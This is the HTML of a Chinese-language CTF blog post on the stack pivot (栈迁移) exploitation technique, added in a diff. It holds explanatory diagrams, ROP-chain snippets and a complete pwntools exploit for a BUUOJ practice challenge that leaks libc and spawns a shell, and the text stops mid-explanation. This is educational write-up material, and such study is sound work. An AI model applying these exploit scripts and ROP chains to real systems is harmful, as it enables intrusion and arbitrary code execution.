@@ -1,0 +1,443 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>Pwn stack pivot | Huayi</title><meta name="author" content="Huayi"><meta name="copyright" content="Huayi"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="攻击原理 Stack Pivot 的提出背景 在实际的栈溢出利用中，经常会遇到以下情况：   溢出空间有限：缓冲区很小，只能覆盖返回地址和少量数据，不足以构造完整的 ROP 链   需要大量 ROP Gadget：复杂的攻击（如 ret2libc）需要多个 gadget 和参数，栈空间不足   栈上数据不可控：虽然可以覆盖返回地址，但栈上的其他数据无法完全控制   Stack Pivot（栈迁移）">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Pwn stack pivot">
+<meta property="og:url" content="http://blog.huaeryi.top/2026/01/13/Pwn-stack-pivot/index.html">
+<meta property="og:site_name" content="Huayi">
+<meta property="og:description" content="攻击原理 Stack Pivot 的提出背景 在实际的栈溢出利用中，经常会遇到以下情况：   溢出空间有限：缓冲区很小，只能覆盖返回地址和少量数据，不足以构造完整的 ROP 链   需要大量 ROP Gadget：复杂的攻击（如 ret2libc）需要多个 gadget 和参数，栈空间不足   栈上数据不可控：虽然可以覆盖返回地址，但栈上的其他数据无法完全控制   Stack Pivot（栈迁移）">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="http://blog.huaeryi.top/image/sheep.png">
+<meta property="article:published_time" content="2026-01-13T08:05:17.000Z">
+<meta property="article:modified_time" content="2026-01-20T09:51:57.476Z">
+<meta property="article:author" content="Huayi">
+<meta property="article:tag" content="pwn">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="http://blog.huaeryi.top/image/sheep.png"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "Pwn stack pivot",
+  "url": "http://blog.huaeryi.top/2026/01/13/Pwn-stack-pivot/",
+  "image": "http://blog.huaeryi.top/image/sheep.png",
+  "datePublished": "2026-01-13T08:05:17.000Z",
+  "dateModified": "2026-01-20T09:51:57.476Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "Huayi",
+      "url": "http://blog.huaeryi.top"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/image/sheep.png"><link rel="canonical" href="http://blog.huaeryi.top/2026/01/13/Pwn-stack-pivot/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/css/index.css"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free/css/all.min.css"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        if (!ttl) return
+        const expiry = Date.now() + ttl * 86400000
+        localStorage.setItem(key, JSON.stringify({ value, expiry }))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return undefined
+        const { value, expiry } = JSON.parse(itemStr)
+        if (Date.now() > expiry) {
+          localStorage.removeItem(key)
+          return undefined
+        }
+        return value
+      }
+    }
+
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => new Promise((resolve, reject) => {
+        const script = document.createElement('script')
+        script.src = url
+        script.async = true
+        Object.entries(attr).forEach(([key, val]) => script.setAttribute(key, val))
+        script.onload = script.onreadystatechange = () => {
+          if (!script.readyState || /loaded|complete/.test(script.readyState)) resolve()
+        }
+        script.onerror = reject
+        document.head.appendChild(script)
+      }),
+      getCSS: (url, id) => new Promise((resolve, reject) => {
+        const link = document.createElement('link')
+        link.rel = 'stylesheet'
+        link.href = url
+        if (id) link.id = id
+        link.onload = link.onreadystatechange = () => {
+          if (!link.readyState || /loaded|complete/.test(link.readyState)) resolve()
+        }
+        link.onerror = reject
+        document.head.appendChild(link)
+      }),
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!false && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const activateDarkMode = () => {
+        document.documentElement.setAttribute('data-theme', 'dark')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.setAttribute('data-theme', 'light')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: {"path":"/search.xml","preload":false,"top_n_per_article":1,"unescape":false,"languages":{"hits_empty":"未找到符合您查询的内容：${query}","hits_stats":"共找到 ${hits} 篇文章"}},
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":200,"highlightFullpage":false,"highlightMacStyle":false},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid/dist/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: true,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: 'Pwn stack pivot',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><meta name="generator" content="Hexo 6.1.0"><link rel="alternate" href="/atom.xml" title="Huayi" type="application/atom+xml">
+</head><body><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="/image/sheep.png" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="site-data text-center"><a href="/archives/"><div class="headline">文章</div><div class="length-num">101</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">40</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">18</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header" style="background-image: url(/image/background.png);"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><img class="site-icon" src="/image/sheep.png" alt="Logo"><span class="site-name">Huayi</span></a><a class="nav-page-title" href="/"><span class="site-name">Pwn stack pivot</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"><div id="search-button"><span class="site-page social-icon search"><i class="fas fa-search fa-fw"></i><span> 搜索</span></span></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="post-info"><h1 class="post-title">Pwn stack pivot</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-01-13T08:05:17.000Z" title="发表于 2026-01-13 16:05:17">2026-01-13</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-01-20T09:51:57.476Z" title="更新于 2026-01-20 17:51:57">2026-01-20</time></span><span class="post-meta-categories"><span class="post-meta-separator">|</span><i class="fas fa-inbox fa-fw post-meta-icon"></i><a class="post-meta-categories" href="/categories/CTF/">CTF</a></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-wordcount"><i class="far fa-file-word fa-fw post-meta-icon"></i><span class="post-meta-label">总字数:</span><span class="word-count">2.6k</span><span class="post-meta-separator">|</span><i class="far fa-clock fa-fw post-meta-icon"></i><span class="post-meta-label">阅读时长:</span><span>9分钟</span></span><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">浏览量:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><h2 id="攻击原理-3">攻击原理</h2>
+<h3 id="Stack-Pivot-的提出背景">Stack Pivot 的提出背景</h3>
+<p>在实际的栈溢出利用中，经常会遇到以下情况：</p>
+<ol>
+<li class="lvl-3">
+<p><strong>溢出空间有限</strong>：缓冲区很小，只能覆盖返回地址和少量数据，不足以构造完整的 ROP 链</p>
+</li>
+<li class="lvl-3">
+<p><strong>需要大量 ROP Gadget</strong>：复杂的攻击（如 ret2libc）需要多个 gadget 和参数，栈空间不足</p>
+</li>
+<li class="lvl-3">
+<p><strong>栈上数据不可控</strong>：虽然可以覆盖返回地址，但栈上的其他数据无法完全控制</p>
+</li>
+</ol>
+<p><strong>Stack Pivot（栈迁移）</strong> 技术通过修改栈指针 <code>rsp</code>，将栈迁移到其他可控制的内存区域（如 bss 段、堆、data 段等），从而获得更大的空间来构造完整的 ROP 链。</p>
+<h3 id="栈迁移的核心原理">栈迁移的核心原理</h3>
+<p>栈迁移的核心是修改 <code>rsp</code> 寄存器，使其指向我们可控的内存区域。关键指令：</p>
+<ol>
+<li class="lvl-3">
+<p><strong><code>leave; ret</code> 指令</strong>：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">leave  ; 等价于 mov rsp, rbp; pop rbp</span><br><span class="line">ret    ; pop rip</span><br></pre></td></tr></table></figure>
+<ul class="lvl-2">
+<li class="lvl-5"><code>leave</code> 会将 <code>rbp</code> 的值赋给 <code>rsp</code>，然后弹出 <code>rbp</code></li>
+<li class="lvl-5">如果我们能控制 <code>rbp</code>，就能控制新的 <code>rsp</code></li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong><code>xchg rsp, rax; ret</code> 等指令</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">直接交换 <code>rsp</code> 和 <code>rax</code> 的值</li>
+<li class="lvl-5">需要先通过 gadget 将目标地址放入 <code>rax</code></li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong><code>mov rsp, rbp; ret</code> 或 <code>mov rsp, rax; ret</code></strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">直接将寄存器值赋给 <code>rsp</code></li>
+</ul>
+</li>
+</ol>
+<h3 id="栈迁移的攻击流程">栈迁移的攻击流程</h3>
+<h4 id="第一阶段：准备新的栈空间">第一阶段：准备新的栈空间</h4>
+<ol>
+<li class="lvl-3">
+<p><strong>选择目标区域</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5"><strong>bss 段</strong>：未初始化的全局变量区域，通常可读写</li>
+<li class="lvl-5"><strong>data 段</strong>：已初始化的全局变量区域</li>
+<li class="lvl-5"><strong>堆</strong>：如果能够控制堆分配</li>
+<li class="lvl-5">确保目标区域可写且地址固定（无 PIE）或可泄露</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>在新栈空间构造 ROP 链</strong>：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 假设新栈地址为 fake_stack</span></span><br><span class="line">fake_stack = bss_addr + <span class="number">0x500</span>  <span class="comment"># 选择一个偏移，避免覆盖其他数据</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 在新栈上构造完整的 ROP 链</span></span><br><span class="line">rop_chain = p64(pop_rdi) + p64(bin_sh) + p64(system_addr)</span><br><span class="line"><span class="comment"># 写入到 fake_stack</span></span><br></pre></td></tr></table></figure>
+</li>
+</ol>
+<h4 id="第二阶段：执行栈迁移">第二阶段：执行栈迁移</h4>
+<ol>
+<li class="lvl-3">
+<p><strong>利用有限的溢出空间</strong>：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 假设只能溢出 0x20 字节</span></span><br><span class="line">payload = <span class="string">b&#x27;A&#x27;</span> * <span class="number">0x18</span>        <span class="comment"># 填充到 rbp</span></span><br><span class="line">payload += p64(fake_stack)   <span class="comment"># 覆盖 saved rbp 为新栈地址</span></span><br><span class="line">payload += p64(leave_ret)    <span class="comment"># 覆盖返回地址为 leave; ret</span></span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>执行流程</strong>：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">函数返回时执行 leave 指令：</span><br><span class="line">  mov rsp, rbp    → rsp 指向 fake_stack（我们覆盖的 saved rbp）</span><br><span class="line">  pop rbp         → 弹出 fake_stack 的值到 rbp（可能不重要）</span><br><span class="line"></span><br><span class="line">然后执行 ret 指令：</span><br><span class="line">  pop rip         → 从新栈（fake_stack）弹出第一个地址</span><br><span class="line">  → 跳转到我们构造的 ROP 链的第一个 gadget</span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>在新栈上执行 ROP 链</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">此时 <code>rsp</code> 已经指向 <code>fake_stack</code></li>
+<li class="lvl-5">后续的 <code>ret</code> 指令会从新栈上依次弹出地址</li>
+<li class="lvl-5">完整执行我们预先构造的 ROP 链</li>
+</ul>
+</li>
+</ol>
+<h3 id="攻击示意图-2">攻击示意图</h3>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br></pre></td><td class="code"><pre><span class="line">原始栈（溢出空间有限）：</span><br><span class="line">+------------------+</span><br><span class="line">|   局部变量        |</span><br><span class="line">+------------------+</span><br><span class="line">|   saved rbp       | ← 覆盖为 fake_stack</span><br><span class="line">+------------------+</span><br><span class="line">|   返回地址        | ← 覆盖为 leave_ret</span><br><span class="line">+------------------+</span><br><span class="line"></span><br><span class="line">新栈（fake_stack，空间充足）：</span><br><span class="line">+------------------+</span><br><span class="line">|   pop_rdi_ret    | ← ROP 链开始</span><br><span class="line">+------------------+</span><br><span class="line">|   bin_sh_addr    |</span><br><span class="line">+------------------+</span><br><span class="line">|   system_addr    |</span><br><span class="line">+------------------+</span><br><span class="line">|   ...            | ← 可以继续构造更长的链</span><br><span class="line">+------------------+</span><br></pre></td></tr></table></figure>
+<h3 id="关键要点-3">关键要点</h3>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><strong>leave_ret gadget</strong>：最常用的栈迁移 gadget，需要找到 <code>leave; ret</code> 或分别找到 <code>leave</code> 和 <code>ret</code></p>
+</li>
+<li class="lvl-2">
+<p><strong>新栈地址选择</strong>：必须选择可写、地址固定（或可泄露）的内存区域</p>
+</li>
+<li class="lvl-2">
+<p><strong>两次写入</strong>：通常需要先写入 ROP 链到新栈，再进行栈迁移</p>
+</li>
+<li class="lvl-2">
+<p><strong>栈对齐</strong>：迁移后的栈也需要满足对齐要求（64位16字节对齐）</p>
+</li>
+<li class="lvl-2">
+<p><strong>地址泄露</strong>：如果目标区域地址不固定（PIE），需要先泄露地址</p>
+</li>
+</ul>
+<h2 id="例题-3">例题</h2>
+<h3 id="Black-Watch-入群题-PWN">[Black Watch 入群题]PWN</h3>
+<p><a target="_blank" rel="noopener" href="https://buuoj.cn/challenges#%5BBlack%20Watch%20%E5%85%A5%E7%BE%A4%E9%A2%98%5DPWN">https://buuoj.cn/challenges#[Black Watch 入群题]PWN</a></p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"><span class="keyword">import</span> sys</span><br><span class="line"><span class="keyword">from</span> LibcSearcher <span class="keyword">import</span> *</span><br><span class="line"></span><br><span class="line">context.terminal = [<span class="string">&#x27;tmux&#x27;</span>, <span class="string">&#x27;sp&#x27;</span>, <span class="string">&#x27;-h&#x27;</span>]</span><br><span class="line">context(log_level=<span class="string">&#x27;debug&#x27;</span>, os=<span class="string">&#x27;linux&#x27;</span>, arch=<span class="string">&#x27;i386&#x27;</span>)</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> <span class="built_in">len</span>(sys.argv) &gt; <span class="number">1</span> <span class="keyword">and</span> sys.argv[<span class="number">1</span>] == <span class="string">&#x27;r&#x27;</span>:</span><br><span class="line">    io = remote(<span class="string">&#x27;node5.buuoj.cn&#x27;</span>, <span class="number">28468</span>)</span><br><span class="line"><span class="keyword">else</span>:</span><br><span class="line">    io = process(<span class="string">&#x27;./spwn&#x27;</span>)</span><br><span class="line">elf = ELF(<span class="string">&#x27;./spwn&#x27;</span>)</span><br><span class="line"></span><br><span class="line">bss = <span class="number">0x0804A300</span></span><br><span class="line">write_plt = elf.plt[<span class="string">&#x27;write&#x27;</span>]</span><br><span class="line">write_got = elf.got[<span class="string">&#x27;write&#x27;</span>]</span><br><span class="line">main_addr = elf.sym[<span class="string">&#x27;main&#x27;</span>]</span><br><span class="line">leave_ret = <span class="number">0x08048511</span></span><br><span class="line"><span class="comment"># 1. fake stack</span></span><br><span class="line"><span class="comment"># write(1, write_got, 4)</span></span><br><span class="line">io.recvuntil(<span class="string">b&#x27;What is your name?&#x27;</span>)</span><br><span class="line">payload1 = p32(write_plt) + p32(main_addr) + p32(<span class="number">1</span>) + p32(write_got) + p32(<span class="number">4</span>)</span><br><span class="line"></span><br><span class="line">io.send(payload1)</span><br><span class="line"><span class="comment"># 2. move ebp</span></span><br><span class="line">io.recvuntil(<span class="string">b&#x27;What do you want to say?&#x27;</span>)</span><br><span class="line">payload2 = <span class="string">b&quot;A&quot;</span>*(<span class="number">0x18</span>) + p32(bss - <span class="number">4</span>) + p32(leave_ret)</span><br><span class="line"><span class="comment"># 巧妙之处：设置 saved_ebp = bss - 4</span></span><br><span class="line"><span class="comment"># leave 指令执行过程：</span></span><br><span class="line"><span class="comment">#   1. mov esp, ebp  → esp = bss - 4</span></span><br><span class="line"><span class="comment">#   2. pop ebp       → 从 bss - 4 位置读取4字节到 ebp（即读取 bss 位置的值）</span></span><br><span class="line"><span class="comment">#                     同时 esp += 4，所以 esp = bss</span></span><br><span class="line"><span class="comment"># 这样执行 ret 时，esp 正好指向 bss（我们写入 ROP 链的位置）</span></span><br><span class="line">io.send(payload2)</span><br><span class="line">write_addr = u32(io.recv(<span class="number">4</span>))</span><br><span class="line">success(<span class="string">f&quot;write_addr = <span class="subst">&#123;<span class="built_in">hex</span>(write_addr)&#125;</span>&quot;</span>)</span><br><span class="line"><span class="comment"># libc = LibcSearcher(&#x27;write&#x27;, write_addr)</span></span><br><span class="line"></span><br><span class="line">libc_base = write_addr - <span class="number">0x0d43c0</span></span><br><span class="line">success(<span class="string">f&quot;libc_base = <span class="subst">&#123;<span class="built_in">hex</span>(libc_base)&#125;</span>&quot;</span>)</span><br><span class="line">system_addr = libc_base + <span class="number">0x3a940</span></span><br><span class="line">binsh_addr = libc_base + <span class="number">0x15902b</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 3</span></span><br><span class="line">io.recvuntil(<span class="string">b&#x27;What is your name?&#x27;</span>)</span><br><span class="line">payload3 = p32(system_addr) + p32(main_addr) + p32(binsh_addr)</span><br><span class="line">io.send(payload3)</span><br><span class="line"></span><br><span class="line"><span class="comment"># 4</span></span><br><span class="line">io.recvuntil(<span class="string">b&#x27;What do you want to say?&#x27;</span>)</span><br><span class="line">io.send(payload2)</span><br><span class="line">io.interactive() </span><br></pre></td></tr></table></figure>
+<h2 id="思路总结-3">思路总结</h2>
+<p>Stack Pivot（栈迁移）是解决溢出空间不足问题的关键技术，通过将栈指针迁移到可控的内存区域，获得足够的空间来构造完整的 ROP 链。</p>
+<h3 id="攻击步骤-3">攻击步骤</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>分析溢出空间限制</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">确定可以覆盖的字节数</li>
+<li class="lvl-5">判断是否足够构造完整的 ROP 链</li>
+<li class="lvl-5">如果不足，考虑使用栈迁移</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>查找栈迁移 Gadget</strong></p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 方法1：使用 ROPgadget</span></span><br><span class="line"><span class="comment"># ROPgadget --binary ./binary | grep &quot;leave&quot;</span></span><br><span class="line"><span class="comment"># ROPgadget --binary ./binary | grep &quot;mov rsp&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 方法2：使用 pwntools</span></span><br><span class="line">rop = ROP(elf)</span><br><span class="line">leave_ret = rop.find_gadget([<span class="string">&#x27;leave&#x27;</span>, <span class="string">&#x27;ret&#x27;</span>])[<span class="number">0</span>]</span><br><span class="line"><span class="comment"># 或者分别查找</span></span><br><span class="line">leave = rop.find_gadget([<span class="string">&#x27;leave&#x27;</span>])[<span class="number">0</span>]</span><br><span class="line">ret = rop.find_gadget([<span class="string">&#x27;ret&#x27;</span>])[<span class="number">0</span>]</span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>选择新栈地址</strong></p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 方法1：使用 bss 段</span></span><br><span class="line">bss_addr = elf.bss()  <span class="comment"># 获取 bss 段起始地址</span></span><br><span class="line">fake_stack = bss_addr + <span class="number">0x500</span>  <span class="comment"># 选择一个偏移</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 方法2：使用 data 段</span></span><br><span class="line">data_addr = elf.symbols[<span class="string">&#x27;__data_start&#x27;</span>]</span><br><span class="line">fake_stack = data_addr + <span class="number">0x100</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 方法3：如果地址不固定，需要先泄露</span></span><br><span class="line"><span class="comment"># 通过其他漏洞泄露地址，然后计算 fake_stack</span></span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>构造新栈上的 ROP 链</strong></p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 在新栈地址上构造完整的 ROP 链</span></span><br><span class="line">rop_chain = <span class="string">b&#x27;&#x27;</span></span><br><span class="line">rop_chain += p64(pop_rdi)      <span class="comment"># 设置第一个参数</span></span><br><span class="line">rop_chain += p64(bin_sh_addr)  <span class="comment"># &quot;/bin/sh&quot; 地址</span></span><br><span class="line">rop_chain += p64(system_addr)  <span class="comment"># system 函数地址</span></span><br><span class="line"><span class="comment"># 可以继续添加更多 gadget</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 将 ROP 链写入新栈（需要找到写入方法）</span></span><br><span class="line"><span class="comment"># 方法1：如果程序有 read/gets 等函数可以写入</span></span><br><span class="line"><span class="comment"># 方法2：如果可以通过其他方式写入</span></span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>执行栈迁移</strong></p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 利用有限的溢出空间</span></span><br><span class="line">offset = <span class="number">0x18</span>  <span class="comment"># 到 saved rbp 的偏移</span></span><br><span class="line"></span><br><span class="line">payload = <span class="string">b&#x27;A&#x27;</span> * offset</span><br><span class="line">payload += p64(fake_stack)   <span class="comment"># 覆盖 saved rbp</span></span><br><span class="line">payload += p64(leave_ret)    <span class="comment"># 覆盖返回地址</span></span><br><span class="line"></span><br><span class="line">io.sendline(payload)</span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>在新栈上执行攻击</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">栈迁移后，<code>rsp</code> 指向 <code>fake_stack</code></li>
+<li class="lvl-5">后续的 <code>ret</code> 指令会从新栈上执行 ROP 链</li>
+<li class="lvl-5">完成最终的攻击目标（如获取 shell）</li>
+</ul>
+</li>
+</ol>
+<h3 id="关键技巧-2">关键技巧</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>leave_ret Gadget 的查找</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">优先查找 <code>leave; ret</code>（一条指令，更稳定）</li>
+<li class="lvl-5">如果没有，可以查找 <code>leave</code> 和 <code>ret</code>，但需要确保它们连续或可以连接</li>
+<li class="lvl-5">某些情况下可以使用 <code>mov rsp, rbp; ret</code> 等替代</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>新栈地址的选择</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5"><strong>bss 段</strong>：最常用，通常可写且地址固定</li>
+<li class="lvl-5"><strong>data 段</strong>：也可用，但需要注意不要覆盖重要数据</li>
+<li class="lvl-5"><strong>堆</strong>：如果能够控制堆分配，也是不错的选择</li>
+<li class="lvl-5"><strong>避免冲突</strong>：选择地址时要有足够偏移，避免覆盖程序使用的数据</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>EBP = bss - 4 的巧妙之处</strong></p>
+<p>在32位系统中，使用 <code>saved_ebp = bss - 4</code> 而不是直接使用 <code>bss</code> 有一个巧妙的技巧：</p>
+<p><strong>leave 指令的执行过程</strong>（32位）：</p>
